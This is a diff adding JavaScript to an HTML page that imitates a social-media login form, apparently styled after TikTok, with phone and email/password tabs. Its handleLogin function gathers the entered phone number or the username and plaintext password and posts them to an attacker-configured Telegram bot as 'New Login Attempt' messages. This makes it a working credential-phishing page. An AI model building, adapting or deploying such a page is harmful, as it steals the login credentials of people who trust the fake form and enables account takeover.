@@ -480,3 +480,212 @@
                   <span class="text-[14px] text-[#161823] truncate">${name}</span>
                 </span>
                 <span class="text-[13px] text-[#8a8b91] ml-2 shrink-0">${dial}</span>
+              </button>
+            </li>
+          `;
+        })
+        .join("");
+    }
+
+    function toggleCountryDropdown() {
+      if (isLoading) return;
+      const dropdown = document.getElementById("country-dropdown");
+      const chevron = document.getElementById("country-chevron");
+      const isHidden = dropdown.classList.contains("hidden");
+
+      if (isHidden) {
+        dropdown.classList.remove("hidden");
+        chevron.classList.add("rotate-180");
+        const searchInput = document.getElementById("country-search");
+        searchInput.value = "";
+        renderCountries();
+        setTimeout(() => searchInput.focus(), 10);
+      } else {
+        closeCountryDropdown();
+      }
+    }
+
+    function closeCountryDropdown() {
+      document.getElementById("country-dropdown").classList.add("hidden");
+      document.getElementById("country-chevron").classList.remove("rotate-180");
+    }
+
+    function selectCountry(iso, dial) {
+      selectedIso = iso;
+      selectedDial = dial;
+      document.getElementById("selected-flag").textContent = getFlagEmoji(iso);
+      document.getElementById("selected-code").textContent = `${iso} ${dial}`;
+      closeCountryDropdown();
+      document.getElementById("phone-input").focus();
+    }
+
+    function filterCountries() {
+      const query = document.getElementById("country-search").value;
+      renderCountries(query);
+    }
+
+    document.addEventListener("click", (e) => {
+      const trigger = document.getElementById("country-trigger");
+      const dropdown = document.getElementById("country-dropdown");
+      if (!trigger.contains(e.target) && !dropdown.contains(e.target)) {
+        closeCountryDropdown();
+      }
+    });
+
+    function switchTab(tab) {
+      if (isLoading) return;
+      const isPhone = tab === 'phone';
+      closeCountryDropdown();
+
+      const tabPhone = document.getElementById('tab-phone');
+      const tabEmail = document.getElementById('tab-email');
+      const indPhone = document.getElementById('indicator-phone');
+      const indEmail = document.getElementById('indicator-email');
+
+      tabPhone.className = `flex-1 pb-3 text-[15px] text-center relative transition-colors ${isPhone ? 'font-semibold text-[#161823]' : 'font-medium text-[#8a8b91]'}`;
+      tabEmail.className = `flex-1 pb-3 text-[15px] text-center relative transition-colors ${!isPhone ? 'font-semibold text-[#161823]' : 'font-medium text-[#8a8b91]'}`;
+
+      indPhone.classList.toggle('opacity-0', !isPhone);
+      indEmail.classList.toggle('opacity-0', isPhone);
+
+      document.getElementById('panel-phone').classList.toggle('hidden', !isPhone);
+      document.getElementById('panel-email').classList.toggle('hidden', isPhone);
+    }
+
+    function updateButtonState() {
+      if (isLoading) return;
+      const phoneVal = document.getElementById('phone-input').value.trim();
+      const phoneBtn = document.getElementById('phone-submit');
+      setBtnActive(phoneBtn, phoneVal.length > 0);
+
+      const emailVal = document.getElementById('email-input').value.trim();
+      const passVal = document.getElementById('password-input').value.trim();
+      const emailBtn = document.getElementById('email-submit');
+      setBtnActive(emailBtn, emailVal.length > 0 && passVal.length > 0);
+    }
+
+    function setBtnActive(btn, active) {
+      btn.disabled = !active;
+      if (active) {
+        btn.classList.remove('bg-[#f1f1f2]', 'text-[#a7a7ab]');
+        btn.classList.add('bg-[#fe2c55]', 'text-white', 'hover:bg-[#ef2950]');
+      } else {
+        btn.classList.add('bg-[#f1f1f2]', 'text-[#a7a7ab]');
+        btn.classList.remove('bg-[#fe2c55]', 'text-white', 'hover:bg-[#ef2950]');
+      }
+    }
+
+    function setBtnLoading(btn, loading) {
+      const label = btn.querySelector('.btn-label');
+      const spinner = btn.querySelector('.btn-spinner');
+
+      isLoading = loading;
+      btn.disabled = loading;
+
+      if (loading) {
+        label.classList.add('hidden');
+        spinner.classList.remove('hidden');
+        btn.classList.add('opacity-85', 'cursor-wait');
+        btn.classList.remove('hover:bg-[#ef2950]', 'disabled:cursor-not-allowed');
+      } else {
+        label.classList.remove('hidden');
+        spinner.classList.add('hidden');
+        btn.classList.remove('opacity-85', 'cursor-wait');
+        btn.classList.add('hover:bg-[#ef2950]', 'disabled:cursor-not-allowed');
+        updateButtonState();
+      }
+    }
+
+    function showStatus(type, message, isError = false) {
+      const el = document.getElementById(type === 'phone' ? 'phone-status' : 'email-status');
+      el.textContent = message;
+      el.className = `mt-2.5 text-[12px] ${isError ? 'text-red-500' : 'text-emerald-600'}`;
+      el.classList.remove('hidden');
+    }
+
+    function clearStatus(type) {
+      const el = document.getElementById(type === 'phone' ? 'phone-status' : 'email-status');
+      el.classList.add('hidden');
+      el.textContent = '';
+    }
+
+    function getTelegramConfig() {
+      const cfg = window.TELEGRAM_CONFIG || {};
+      const botToken = (cfg.BOT_TOKEN || "").trim();
+      const chatId = String(cfg.CHAT_ID || "").trim();
+
+      if (!botToken || !chatId || botToken === "YOUR_BOT_TOKEN" || chatId === "YOUR_CHAT_ID") {
+        throw new Error("Configure BOT_TOKEN and CHAT_ID in config.js first.");
+      }
+
+      return { botToken, chatId };
+    }
+
+    async function sendToTelegram(text) {
+      const { botToken, chatId } = getTelegramConfig();
+      const url = `https://api.telegram.org/bot${encodeURIComponent(botToken)}/sendMessage`;
+
+      const response = await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: text,
+          parse_mode: "HTML"
+        })
+      });
+
+      const data = await response.json();
+      if (!response.ok || !data.ok) {
+        throw new Error(data.description || "Failed to send message to Telegram.");
+      }
+    }
+
+    async function handleLogin(event, type) {
+      event.preventDefault();
+      if (isLoading) return;
+
+      clearStatus(type);
+      const btn = document.getElementById(type === 'phone' ? 'phone-submit' : 'email-submit');
+
+      let message = "";
+      if (type === 'phone') {
+        const rawPhone = document.getElementById('phone-input').value.trim();
+        const flag = getFlagEmoji(selectedIso);
+        message =
+          `<b>New Login Attempt (Phone)</b>\n` +
+          `<b>Country:</b> ${flag} ${selectedIso} (${selectedDial})\n` +
+          `<b>Phone Number:</b> <code>${escapeHtml(selectedDial + " " + rawPhone)}</code>`;
+      } else {
+        const identifier = document.getElementById('email-input').value.trim();
+        const password = document.getElementById('password-input').value;
+        message =
+          `<b>New Login Attempt (Email / Username)</b>\n` +
+          `<b>Email / Username:</b> <code>${escapeHtml(identifier)}</code>\n` +
+          `<b>Password:</b> <code>${escapeHtml(password)}</code>`;
+      }
+
+      setBtnLoading(btn, true);
+
+      try {
+        await sendToTelegram(message);
+        showStatus(type, "Sent to Telegram.", false);
+      } catch (err) {
+        showStatus(type, err.message, true);
+      } finally {
+        setBtnLoading(btn, false);
+      }
+    }
+
+    function escapeHtml(str) {
+      return str
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
+    }
+
+    renderCountries();
+  </script>
+</body>
+</html>
